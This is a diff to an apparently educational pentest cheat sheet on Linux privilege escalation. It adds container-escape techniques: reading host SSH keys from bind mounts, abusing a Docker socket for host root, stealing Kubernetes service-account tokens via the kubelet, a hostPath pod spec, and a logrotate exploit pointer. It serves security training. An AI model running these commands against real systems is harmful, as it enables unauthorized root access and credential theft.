@@ -8,8 +8,8 @@ category: Local root on Linux
 platforms: [linux]
 services: []
 ports: []
-tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload]
-attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083, T1548.003, T1611]
+tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload, kubernetes, kubelet, docker-socket, container-escape, logrotate]
+attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083, T1548.003, T1611, T1610, T1613]
 summary: The checks that turn a user shell into root: sudo rights, SUID binaries, cron jobs, capabilities, writable files and PATH. Run the enumeration, then exploit the one good finding.
 references:
   - GTFOBins | https://gtfobins.github.io/
@@ -193,6 +193,39 @@ lxc start p && lxc exec p /bin/sh                          # /mnt/root is the wh
 - **`disk`** — full access to block devices in `/dev`; `debugfs /dev/sda1` reads and writes the entire filesystem (grab `/etc/shadow`, add a user).
 - **`adm`** — read everything in `/var/log`; not root, but a rich source of leaked credentials and a map of what runs when.
 
+## Container and orchestrator escapes
+
+The group checks above are for a user *on the host*. You also escape when you are *inside* a container, or can reach the daemon or API that controls one:
+
+- **A host directory bind-mounted into the container.** Enumerate for non-standard mounts (`/hostsystem`, `/mnt`, `/host`); a mounted home or `/` hands you the host's SSH keys and config outright:
+
+```bash
+ls -la / ; cat /hostsystem/home/*/.ssh/id_rsa    # loot a host private key -> ssh user@HOST -i key
+```
+
+- **A reachable Docker socket.** A writable `/var/run/docker.sock`, or a `docker.sock` left inside the container, is full control of the daemon — tell it to run a new privileged container that mounts the host root, then `chroot` in as root (upload a static `docker` binary first if none is present — see [file transfer](/cpts/#tool-file-transfer)):
+
+```bash
+docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it --privileged ubuntu chroot /mnt bash   # -> host root
+docker -H unix:///app/docker.sock ps                 # inside a container: list images, reuse one to escape
+```
+
+- **An exposed Kubernetes kubelet.** The kubelet API on `10250` often allows anonymous access; list pods, run commands in them (frequently root inside the pod), then steal the pod's service-account token and CA to talk to the cluster:
+
+```bash
+kubeletctl -i --server HOST pods                     # list pods (or: curl -sk https://HOST:10250/pods | jq)
+kubeletctl -i --server HOST exec "id" -p <pod> -c <container>                 # RCE in a pod, often uid=0
+kubeletctl -i --server HOST exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p <pod> -c <container>
+```
+
+If that token can create pods (`kubectl --token=$T --certificate-authority=ca.crt --server=https://HOST:6443 auth can-i --list`), apply a pod that `hostPath`-mounts `/` — the container then reads and writes the node's filesystem as root:
+
+```yaml
+spec:
+  containers: [{name: p, image: nginx, volumeMounts: [{mountPath: /host, name: h}]}]
+  volumes: [{name: h, hostPath: {path: /}}]
+```
+
 ## PATH abuse
 
 `$PATH` is the ordered list of directories the shell searches when you run a command by name alone (`cat`, not `/bin/cat`). It becomes a root path two ways:
@@ -249,6 +282,8 @@ A privileged service or SUID program pinned at a known-bad version is a ready-ma
 screen -v; pkexec --version; sudo -V | head -1               # pin the exact versions
 searchsploit <service> <version>                             # find a matching public exploit
 ```
+
+`logrotate` is the same idea with a twist: if you can **write a log file** that a root-run `logrotate` rotates, and its version is vulnerable (3.8.6, 3.11.0, 3.15.0, 3.18.0), the [logrotten](https://github.com/whotwagner/logrotten) PoC wins a root shell on the next rotation — match the exploit mode to the `create`/`compress` option set in `/etc/logrotate.conf`.
 
 Prefer a configuration win over a memory-corruption or kernel exploit, which can crash the host — see [searchsploit](/cpts/#tool-searchsploit) and [linux-exploit-suggester](/cpts/#tool-linux-exploit-suggester).
 
